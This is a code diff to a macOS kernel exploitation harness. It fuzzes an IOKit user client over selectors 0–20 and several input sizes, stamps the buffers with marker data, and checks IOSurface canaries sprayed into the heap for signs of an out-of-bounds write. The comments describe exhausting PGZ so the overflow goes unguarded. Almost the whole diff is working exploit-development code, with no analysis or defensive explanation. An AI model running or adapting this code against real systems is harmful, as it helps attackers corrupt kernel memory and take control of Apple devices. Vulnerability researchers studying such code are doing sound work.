@@ -170,46 +170,48 @@ int main() {
     uint8_t output[4096];
     int corruption_found = 0;
 
-    /* Save full input bytes to a separate file for replay.
-     * After crash, last written entry = the crash trigger. */
-    int inputfd = open("/Users/dmaynor/v047-pgz-inputs.bin",
-                       O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    /* Replicate the EXACT fuzzer pattern that produced OOB:
+     * iterate selectors 0-20, sizes 4..4096, random data.
+     * The original fuzzer hit OOB at sel=5 sz=4096 after ~59 attempts.
+     * Most calls return errors harmlessly. The OOB happens when a
+     * specific random combination passes validation on sel 4 or 5. */
+    size_t sizes[] = {4, 8, 16, 32, 64, 128, 256, 512, 1024, 4096};
+    int nsizes = sizeof(sizes) / sizeof(sizes[0]);
+    int attempt = 0;
 
-    for (int attempt = 0; attempt < 2000 && !corruption_found; attempt++) {
-        /* Fully random — no capping. Let the crash happen.
-         * With PGZ exhausted, OOB will be unguarded.
-         * NULL derefs still crash but that's a different path. */
-        arc4random_buf(input, sizeof(input));
+    for (int iter = 0; iter < 10 && !corruption_found; iter++) {
+        for (int sel = 0; sel <= 20 && !corruption_found; sel++) {
+            for (int si = 0; si < nsizes && !corruption_found; si++) {
+                size_t sz = sizes[si];
+                arc4random_buf(input, sz);
 
-        /* Stamp data region with CORRUPT! */
-        for (int j = 0x84; j < 4096 - 7; j += 8)
-            memcpy(input + j, "CORRUPT!", 8);
+                /* Stamp CORRUPT! in data if large enough */
+                if (sz >= 0x90) {
+                    for (int j = 0x84; j < (int)sz - 7; j += 8)
+                        memcpy(input + j, "CORRUPT!", 8);
+                }
 
-        /* Log attempt number + first 128 bytes + offset 0x7C value */
-        {
-            char line[512];
-            uint32_t resize = *(uint32_t *)(input + 0x7C);
-            int len = snprintf(line, sizeof(line),
-                "attempt=%d resize=0x%08x hex=", attempt, resize);
-            for (int b = 0; b < 128; b++)
-                len += snprintf(line + len, sizeof(line) - len, "%02x", input[b]);
-            len += snprintf(line + len, sizeof(line) - len, "\n");
-            if (logfd >= 0) { write(logfd, line, len); fcntl(logfd, F_FULLFSYNC); }
+                /* Log every attempt */
+                {
+                    char line[256];
+                    int len = snprintf(line, sizeof(line),
+                        "attempt=%d sel=%d sz=%zu\n", attempt, sel, sz);
+                    if (logfd >= 0) { write(logfd, line, len); fcntl(logfd, F_FULLFSYNC); }
+                }
+
+                size_t outsz = sizeof(output);
+                kr = IOConnectCallStructMethod(conn, sel, input, sz,
+                                               output, &outsz);
+                attempt++;
+
+                if (attempt % 100 == 0)
+                    logmsg("  attempt %d (iter=%d sel=%d sz=%zu): 0x%08x\n",
+                           attempt, iter, sel, sz, kr);
+            }
         }
+        logmsg("[*] Iteration %d complete (%d attempts)\n", iter, attempt);
 
-        /* Also save full 4096-byte input for exact replay */
-        if (inputfd >= 0) {
-            uint32_t marker = attempt;
-            write(inputfd, &marker, 4);
-            write(inputfd, input, 4096);
-            fcntl(inputfd, F_FULLFSYNC);
-        }
-
-        size_t outsz = sizeof(output);
-        kr = IOConnectCallStructMethod(conn, 5, input, sizeof(input),
-                                       output, &outsz);
-
-        /* Check odd canaries for corruption after every attempt */
+        /* Check canaries after each full iteration */
         for (int i = 1; i < SPRAY_COUNT; i += 2) {
             NSString *key = [NSString stringWithFormat:@"canary_%d", i];
             CFTypeRef val = IOSurfaceCopyValue(target, (__bridge CFStringRef)key);
@@ -280,12 +282,10 @@ int main() {
             CFRelease(val);
         }
 
-        if (attempt % 100 == 0 && !corruption_found)
-            logmsg("  attempt %d: no corruption yet (kr=0x%08x)\n", attempt, kr);
-    }
+    } /* end iter loop */
 
     if (!corruption_found) {
-        logmsg("\n[*] 1000 attempts, no corruption detected.\n");
+        logmsg("\n[*] %d attempts across 10 iterations, no corruption detected.\n", attempt);
         logmsg("[*] PGZ may still be active or OOB landed in non-canary slots.\n");
     }
 
